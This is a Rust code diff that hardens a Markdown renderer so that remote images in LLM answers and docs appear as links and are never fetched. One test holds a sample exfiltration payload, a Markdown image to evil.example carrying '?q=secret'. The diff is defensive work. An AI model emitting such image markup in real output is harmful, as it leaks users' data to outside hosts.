@@ -1,6 +1,7 @@
 //! The page of a collected Markdown doc (and the narrative of a use case, WEB-118): the doc rendered to HTML with its raw
-//! HTML shown as text and its links of an unsafe scheme dropped (a doc of the
-//! repository is not trusted more than the LLM output), each heading carrying
+//! HTML shown as text, its links of an unsafe scheme dropped (a doc of the
+//! repository is not trusted more than the LLM output) and its remote images shown as links, so
+//! the page fetches nothing outside the machine (WEB-126), each heading carrying
 //! the anchor the links of the item pages point to. A narrative shown inside its page keeps
 //! the first two rules, its headings set under the section that holds it, with no anchor, and
 //! its relative links led where they lead from its Markdown page (`NarrativeLinks`).
@@ -149,9 +150,11 @@ fn render(markdown: &str, flavour: Flavour) -> (String, Option<String>) {
     let options = Options::ENABLE_TABLES | Options::ENABLE_STRIKETHROUGH;
     let mut events = Vec::new();
     let mut title = None;
-    // A link or an image dropped for its scheme: its end is dropped too.
-    let mut dropped: Vec<TagEnd> = Vec::new();
+    let mut open = OpenLinks::default();
     for (event, range) in Parser::new_ext(markdown, options).into_offset_iter() {
+        if !matches!(event, Event::End(TagEnd::Image)) {
+            open.text_seen();
+        }
         let event = match event {
             Event::Start(Tag::Heading {
                 level,
@@ -177,43 +180,17 @@ fn render(markdown: &str, flavour: Flavour) -> (String, Option<String>) {
             Event::End(TagEnd::Heading(level)) if matches!(flavour, Flavour::Narrative(_)) => {
                 Event::End(TagEnd::Heading(two_levels_down(level)))
             }
-            Event::Start(Tag::Link {
-                link_type,
-                dest_url,
-                title,
-                id,
-            }) => {
-                let Some(dest_url) = led(&dest_url, link_type, flavour) else {
-                    dropped.push(TagEnd::Link);
+            Event::Start(tag @ (Tag::Link { .. } | Tag::Image { .. })) => {
+                let Some(tag) = open.start(tag, flavour) else {
                     continue;
                 };
-                Event::Start(Tag::Link {
-                    link_type,
-                    dest_url,
-                    title,
-                    id,
-                })
+                Event::Start(tag)
             }
-            Event::Start(Tag::Image {
-                link_type,
-                dest_url,
-                title,
-                id,
-            }) => {
-                let Some(dest_url) = led(&dest_url, link_type, flavour) else {
-                    dropped.push(TagEnd::Image);
+            Event::End(end @ (TagEnd::Link | TagEnd::Image)) => {
+                let Some(end) = open.end(end, &mut events) else {
                     continue;
                 };
-                Event::Start(Tag::Image {
-                    link_type,
-                    dest_url,
-                    title,
-                    id,
-                })
-            }
-            Event::End(end) if dropped.last() == Some(&end) => {
-                dropped.pop();
-                continue;
+                Event::End(end)
             }
             Event::Html(raw) | Event::InlineHtml(raw) => Event::Text(raw),
             event => event,
@@ -223,6 +200,125 @@ fn render(markdown: &str, flavour: Flavour) -> (String, Option<String>) {
     let mut out = String::new();
     html::push_html(&mut out, events.into_iter());
     (out, title)
+}
+
+/// The links and images open at a point of the Markdown, and what each of their ends becomes.
+#[derive(Default)]
+struct OpenLinks<'a> {
+    /// Whether each open link is kept.
+    links: Vec<bool>,
+    images: Vec<ImageEnd<'a>>,
+}
+
+/// What the end of an open image becomes.
+enum ImageEnd<'a> {
+    /// An image of a safe URL, shown as is.
+    Kept,
+    /// An image of an unsafe URL, shown as its alt text alone (WEB-50).
+    Dropped,
+    /// A remote image (WEB-126): the end of a link to `url`, or nothing `in_link`, its `url` as its
+    /// text while its alt text is `blank`.
+    Remote {
+        url: CowStr<'a>,
+        in_link: bool,
+        blank: bool,
+    },
+}
+
+impl<'a> OpenLinks<'a> {
+    /// Some text of the innermost image: its alt text is not blank.
+    fn text_seen(&mut self) {
+        if let Some(ImageEnd::Remote { blank, .. }) = self.images.last_mut() {
+            *blank = false;
+        }
+    }
+
+    /// The start of a link or an image as it is shown, `None` when it is shown as its text alone.
+    fn start(&mut self, tag: Tag<'a>, flavour: Flavour) -> Option<Tag<'a>> {
+        match tag {
+            Tag::Link {
+                link_type,
+                dest_url,
+                title,
+                id,
+            } => {
+                let dest_url = led(&dest_url, link_type, flavour);
+                self.links.push(dest_url.is_some());
+                Some(Tag::Link {
+                    link_type,
+                    dest_url: dest_url?,
+                    title,
+                    id,
+                })
+            }
+            Tag::Image {
+                link_type,
+                dest_url,
+                title,
+                id,
+            } if remote(&dest_url) => {
+                let in_link = self.links.contains(&true)
+                    || self
+                        .images
+                        .iter()
+                        .any(|end| matches!(end, ImageEnd::Remote { in_link: false, .. }));
+                self.images.push(ImageEnd::Remote {
+                    url: dest_url.clone(),
+                    in_link,
+                    blank: true,
+                });
+                (!in_link).then_some(Tag::Link {
+                    link_type,
+                    dest_url,
+                    title,
+                    id,
+                })
+            }
+            Tag::Image {
+                link_type,
+                dest_url,
+                title,
+                id,
+            } => {
+                let dest_url = led(&dest_url, link_type, flavour);
+                self.images.push(if dest_url.is_some() {
+                    ImageEnd::Kept
+                } else {
+                    ImageEnd::Dropped
+                });
+                Some(Tag::Image {
+                    link_type,
+                    dest_url: dest_url?,
+                    title,
+                    id,
+                })
+            }
+            tag => Some(tag),
+        }
+    }
+
+    /// The end of a link or an image as it is shown, after the URL of a remote image of blank alt
+    /// text pushed to `events`; `None` when it is shown as its text alone.
+    fn end(&mut self, end: TagEnd, events: &mut Vec<Event<'a>>) -> Option<TagEnd> {
+        match end {
+            TagEnd::Link => self.links.pop().unwrap_or(true).then_some(TagEnd::Link),
+            TagEnd::Image => match self.images.pop() {
+                Some(ImageEnd::Dropped) => None,
+                Some(ImageEnd::Remote {
+                    url,
+                    in_link,
+                    blank,
+                }) => {
+                    if blank {
+                        events.push(Event::Text(url));
+                    }
+                    (!in_link).then_some(TagEnd::Link)
+                }
+                Some(ImageEnd::Kept) | None => Some(TagEnd::Image),
+            },
+            end => Some(end),
+        }
+    }
 }
 
 /// `segment` with its `%XX` escapes decoded, as a browser asks for the file; an escape that is
@@ -293,6 +389,22 @@ fn heading_text(source: &str) -> String {
     line.trim_start_matches('#').trim().to_string()
 }
 
+/// An image the browser would fetch from another host (WEB-126): the scheme `http` or `https`, or
+/// a URL of the scheme of the page (two characters each `/` or `\\`), read as a browser reads it.
+fn remote(url: &str) -> bool {
+    if let Some(scheme) = scheme(url) {
+        return ["http", "https"]
+            .iter()
+            .any(|s| scheme.eq_ignore_ascii_case(s));
+    }
+    url.chars()
+        .filter(|c| !c.is_ascii_whitespace() && !c.is_control())
+        .take(2)
+        .filter(|c| matches!(c, '/' | '\\'))
+        .count()
+        == 2
+}
+
 /// A relative URL, or one of the schemes `http`, `https` and `mailto`. The
 /// blanks and control characters a browser ignores are ignored too, so
 /// `java\tscript:` counts as `javascript:`.
@@ -346,5 +458,23 @@ mod tests {
         ] {
             assert!(safe_url(safe), "{safe}");
         }
+    }
+
+    // spec: WEB-126 (internal: the answers and proposals of the ask page are rendered by `markdown_html`, the fakes of the ask page would only repeat this through the agent loop)
+    #[test]
+    fn a_remote_image_of_an_answer_is_shown_as_a_link() {
+        let html = markdown_html("See ![the chart](https://evil.example/?q=secret).");
+        assert!(!html.contains("<img"), "{html}");
+        assert!(
+            html.contains("<a href=\"https://evil.example/?q=secret\">the chart</a>"),
+            "{html}"
+        );
+    }
+
+    // spec: WEB-126 (internal: a narrative resolves its relative URLs, a remote one is not resolved)
+    #[test]
+    fn a_remote_image_of_a_narrative_is_shown_as_a_link() {
+        let html = narrative_html("![logo](//cdn.example/a.png)", &NarrativeLinks::none()).unwrap();
+        assert_eq!(html, "<p><a href=\"//cdn.example/a.png\">logo</a></p>\n");
     }
 }
